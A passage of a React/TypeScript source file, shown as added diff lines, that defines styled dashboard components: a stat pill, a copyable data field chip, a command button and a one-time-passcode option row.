+   610→// ─── Stat pill ─────────────────────────────────────────────────────────
+   611→function StatPill({ label, value, color }: { label: string; value: number; color: string }) {
+   612→  return (
+   613→    <div style={{ display:'flex', alignItems:'center', gap:'4px' }}>
+   614→      <span style={{ fontSize:'11px', color: C.textDim, fontWeight:500 }}>{label}:</span>
+   615→      <span style={{ fontSize:'15px', fontWeight:700, color }}>{value}</span>
+   616→    </div>
+   617→  );
+   618→}
+   619→
+   620→// ─── Data field chip ───────────────────────────────────────────────────
+   621→function DataField({ icon, label, value, onCopy, copied, mono }: {
+   622→  icon: React.ReactNode; label: string; value: string;
+   623→  onCopy: () => void; copied: boolean; mono?: boolean;
+   624→}) {
+   625→  return (
+   626→    <div style={{
+   627→      display:'flex', alignItems:'center', gap:'6px',
+   628→      backgroundColor:'#1A1A1A', borderRadius:'7px',
+   629→      padding:'5px 9px', border:`1px solid ${C.border2}`,
+   630→      flexShrink: 0,
+   631→    }}>
+   632→      {icon}
+   633→      {label && <span style={{ fontSize:'10px', color: C.textDim, textTransform:'uppercase', letterSpacing:'0.04em', fontWeight:600, flexShrink:0 }}>{label}</span>}
+   634→      <span style={{
+   635→        fontSize:'16px', color: '#FFFFFF', fontWeight:600,
+   636→        fontFamily: mono ? 'monospace' : 'inherit',
+   637→        whiteSpace:'nowrap', overflow:'hidden', textOverflow:'ellipsis',
+   638→        flex: '1 1 auto', minWidth: 0,
+   639→      }}>
+   640→        {value}
+   641→      </span>
+   642→      <button onClick={onCopy} style={{
+   643→        background:'none', border:'none', cursor:'pointer', padding:0, display:'flex', marginLeft:'2px', flexShrink:0,
+   644→      }}>
+   645→        {copied ? <Check size={13} color={C.green} /> : <Copy size={13} color={C.textDim} />}
+   646→      </button>
+   647→    </div>
+   648→  );
+   649→}
+   650→
+   651→// ─── Command button ───────────────────────────────────────────────────
+   652→function CmdBtn({ onClick, color, label, icon }: {
+   653→  onClick: () => void; color: string; label: string; icon?: React.ReactNode;
+   654→}) {
+   655→  return (
+   656→    <button onClick={onClick} style={{
+   657→      height:'32px', borderRadius:'7px',
+   658→      backgroundColor: color, border:'none',
+   659→      cursor:'pointer', display:'flex', alignItems:'center',
+   660→      justifyContent:'center', gap:'4px', padding:'0 12px', flexShrink:0,
+   661→      transition:'all 0.12s',
+   662→      boxShadow:'0 1px 3px rgba(0,0,0,0.3)',
+   663→    }} onMouseEnter={e => { e.currentTarget.style.filter = 'brightness(1.15)'; e.currentTarget.style.transform = 'translateY(-1px)'; }}
+   664→      onMouseLeave={e => { e.currentTarget.style.filter = 'brightness(1)'; e.currentTarget.style.transform = 'translateY(0)'; }}
+   665→      onMouseDown={e => { e.currentTarget.style.transform = 'translateY(0) scale(0.96)'; }}
+   666→      onMouseUp={e => { e.currentTarget.style.transform = 'translateY(-1px)'; }}>
+   667→      {icon}
+   668→      <span style={{ fontSize:'12px', fontWeight:700, color:'#FFFFFF', whiteSpace:'nowrap', textTransform:'uppercase', letterSpacing:'0.03em' }}>{label}</span>
+   669→    </button>
+   670→  );
+   671→}
+   672→
+   673→// ─── OTP option row ───────────────────────────────────────────────────
+   674→function OtpOption({ letter, color, title, desc, onClick }: {
+   675→  letter: string; color: string; title: string; desc: string; onClick: () => void;
+   676→}) {
+   677→  return (
+   678→    <button onClick={onClick} style={{
+   679→      width:'100%', padding:'10px 12px', borderRadius:'8px',
+   680→      border:`1px solid ${C.border}`, backgroundColor: C.surface2,
+   681→      cursor:'pointer', display:'flex', alignItems:'center', gap:'10px', textAlign:'left',
+   682→      transition:'all 0.12s',
+   683→    }} onMouseEnter={e => { e.currentTarget.style.backgroundColor = `${color}0D`; e.currentTarget.style.borderColor = `${color}30`; }}
+   684→      onMouseLeave={e => { e.currentTarget.style.backgroundColor = C.surface2; e.currentTarget.style.borderColor = C.border; }}>
+   685→      <div style={{
+   686→        width:'30px', height:'30px', borderRadius:'7px', flexShrink:0,
+   687→        backgroundColor: `${color}15`, display:'flex', alignItems:'center', justifyContent:'center',
+   688→      }}>
+   689→        <span style={{ fontSize:'13px', fontWeight:700, color }}>{letter}</span>
+   690→      </div>
+   691→      <div style={{ flex:1, minWidth:0 }}>
+   692→        <div style={{ fontSize:'12px', fontWeight:600, color: C.text }}>{title}</div>
+   693→        <div style={{ fontSize:'10px', color: C.textFaint, marginTop:'1px' }}>{desc}</div>
+   694→      </div>
+   695→      <ArrowRight size={12} color={C.textFaint} />
+   696→    </button>
+   697→  );
+   698→}
+   699→
